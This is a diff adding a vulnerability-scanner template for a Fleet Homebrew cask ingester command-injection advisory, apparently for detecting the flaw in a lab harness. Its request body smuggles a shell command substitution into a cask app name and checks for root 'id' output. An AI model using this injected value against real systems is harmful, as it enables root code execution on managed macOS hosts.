@@ -1,0 +1,61 @@
+id: ghsa-fv3p-h7wv-2jgm
+
+info:
+  name: Fleet-maintained apps Homebrew cask OS command injection (GHSA-fv3p-h7wv-2jgm)
+  author: oneday
+  severity: high
+  description: |
+    The Fleet-maintained apps Homebrew ingester interpolated Homebrew cask metadata
+    into generated macOS install/uninstall scripts without escaping shell
+    metacharacters at every interpolation site (app artifact paths, pkg filenames,
+    binary symlink paths, pkg choice XML heredoc and uninstall script directives).
+    A cask whose metadata carries $(...) or backticks therefore yields a script that
+    executes that command as root when fleetd runs it on a managed macOS host.
+
+    The flaw lives in the build-time ingestion pipeline, so there is no Fleet server
+    HTTP endpoint that reaches it. This template targets the lab harness that builds
+    the real Fleet ingester of the affected release and executes the generated
+    uninstall script the way fleetd would. It matches only when the injected command
+    substitution actually runs: the response must carry the output of `id` and the
+    echoed marker, which the fixed ingester (which backslash-escapes the payload)
+    cannot produce.
+  reference:
+    - https://github.com/fleetdm/fleet/security/advisories/GHSA-fv3p-h7wv-2jgm
+    - https://github.com/fleetdm/fleet/pull/51324
+    - https://github.com/fleetdm/fleet/commit/cbf639b3f345019ff8f9dfeac69713a728a5dee5
+  classification:
+    cve-id: CVE-2026-101045
+    cwe-id:
+      - CWE-78
+      - CWE-88
+    cvss-metrics: CVSS:3.1/AV:N/AC:H/PR:H/UI:N/S:C/C:H/I:H/A:H
+    cvss-score: 8.0
+  metadata:
+    vendor: Fleet
+    product: Fleet Device Management
+    verified: true
+  tags: cve,cve2026,oneday,command-injection,fleet,homebrew,ghsa
+
+http:
+  - method: POST
+    # RootURL (scheme://host:port) instead of BaseURL: BaseURL keeps any path the
+    # scanner was pointed at (e.g. /health), which would turn this into /health/exploit.
+    path:
+      - "{{RootURL}}/exploit"
+    headers:
+      Content-Type: application/json
+    body: |
+      {"script":"uninstall","cask":{"token":"fma-lab-probe","name":["FMA Lab Probe"],"version":"1.0.0","url":"https://example.invalid/FMAProbe.zip","sha256":"0000000000000000000000000000000000000000000000000000000000000000","artifacts":[{"app":["$(id >&2; echo ONEDAY_FMA_RCE_9d41c2 >&2; echo probe).app"]}]}}
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - "ONEDAY_FMA_RCE_9d41c2"
+      - type: word
+        part: body
+        words:
+          - "uid=0(root)"
